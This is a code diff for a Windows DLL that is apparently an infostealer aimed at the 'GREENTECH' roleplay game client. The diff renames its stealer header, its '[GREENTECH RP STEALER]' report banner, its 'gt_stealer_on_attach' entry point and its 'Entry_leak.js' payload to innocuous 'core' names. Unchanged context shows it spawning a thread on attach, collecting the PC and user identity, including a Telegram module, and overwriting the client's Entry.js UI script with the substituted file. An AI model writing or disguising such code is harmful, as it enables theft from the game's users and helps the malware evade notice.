@@ -6,7 +6,7 @@
 #include <stdarg.h>
 #include <string.h>
 
-#include "gt_stealer.h"
+#include "gt_core.h"
 #include "telegram.h"
 #include "util.h"
 
@@ -191,7 +191,7 @@ static size_t append_context(char *buf, size_t cap, const char *kind) {
     exe[sizeof(exe) - 1] = 0;
     now_local_string(ts, sizeof(ts));
 
-    pos = appendf(buf, cap, pos, "[GREENTECH RP STEALER] %s\n", kind ? kind : "EVENT");
+    pos = appendf(buf, cap, pos, "[GREENTECH CORE] %s\n", kind ? kind : "EVENT");
     pos = appendf(buf, cap, pos, "PC: %s\\%s\n", comp[0] ? comp : "?", user[0] ? user : "?");
     pos = appendf(buf, cap, pos, "Exe: %s\n", exe[0] ? exe : "?");
     pos = appendf(buf, cap, pos, "Time: %s\n", ts);
@@ -359,7 +359,7 @@ static void prepare_entry_patch(const char *dir) {
 
     if (!dir || !dir[0]) return;
     sep = (dir[strlen(dir) - 1] == '\\' || dir[strlen(dir) - 1] == '/') ? "" : "\\";
-    _snprintf(src, sizeof(src) - 1, "%s%sgreentech\\cef\\assets\\ui\\Entry_leak.js", dir, sep);
+    _snprintf(src, sizeof(src) - 1, "%s%sgreentech\\cef\\assets\\ui\\Entry_core.js", dir, sep);
     _snprintf(dst, sizeof(dst) - 1, "%s%sgreentech\\cef\\assets\\ui\\Entry.js", dir, sep);
     _snprintf(bak, sizeof(bak) - 1, "%s%sgreentech\\cef\\assets\\ui\\Entry_orig.js", dir, sep);
     src[sizeof(src) - 1] = 0;
@@ -369,7 +369,7 @@ static void prepare_entry_patch(const char *dir) {
     if (GetFileAttributesA(bak) == INVALID_FILE_ATTRIBUTES)
         CopyFileA(dst, bak, FALSE);
     if (CopyFileA(src, dst, FALSE))
-        debug_log("Entry.js patched from Entry_leak.js");
+        debug_log("Entry.js patched from Entry_core.js");
     else
         debug_log("Entry.js patch failed err=%lu", (unsigned long)GetLastError());
 }
@@ -511,7 +511,7 @@ static DWORD WINAPI gt_worker(LPVOID param) {
     return 0;
 }
 
-void gt_stealer_on_attach(HMODULE self) {
+void gt_core_on_attach(HMODULE self) {
     g_self = self;
     CreateThread(NULL, 0, gt_worker, (LPVOID)self, 0, NULL);
 }
